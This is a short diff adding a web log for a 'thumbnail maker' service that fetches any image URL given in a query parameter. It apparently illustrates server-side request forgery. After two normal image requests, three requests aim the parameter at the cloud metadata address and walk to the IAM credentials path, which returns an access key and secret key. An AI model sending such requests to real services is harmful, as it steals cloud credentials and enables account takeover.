@@ -1,0 +1,7 @@
+Web log of the livestream "thumbnail maker". It downloads any picture you give it with ?url=... and makes a small preview.
+
+10:02:11  GET /thumb?url=https://pinyonridge.example/img/moon.jpg                                         200
+10:02:40  GET /thumb?url=https://pinyonridge.example/img/saturn.jpg                                       200
+10:05:03  GET /thumb?url=http://169.254.169.254/latest/meta-data/                                         200
+10:05:21  GET /thumb?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/                200  body: ds-stream-role
+10:05:37  GET /thumb?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/ds-stream-role  200  body: {AccessKeyId..., SecretAccessKey...}
